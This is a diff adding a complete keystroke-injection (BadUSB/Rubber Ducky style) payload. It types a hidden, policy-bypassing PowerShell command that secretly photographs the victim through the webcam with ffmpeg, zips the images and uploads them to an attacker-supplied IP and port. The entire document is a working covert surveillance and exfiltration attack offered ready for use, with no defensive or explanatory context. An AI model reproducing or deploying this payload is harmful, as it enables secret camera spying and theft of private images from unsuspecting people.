@@ -1,0 +1,10 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "$o=$env:TEMP+'\wc';if(Test-Path $o){rm $o -Recurse
+STRING  -Force};mkdir $o|Out-Null;ffmpeg -f dshow -i video="default" -frames:v 5 -y ($o+'\c%d.jpg')
+STRING  2>$null;if(Test-Path ($o+'\c1.jpg')){Compress-Archive -Path ($o+'\*') -DestinationPath
+STRING  ($env:TEMP+'\wc.zip') -Force;$w=New-Object
+STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$env:TEMP+'\wc.zip')|Out-Null}"
+ENTER
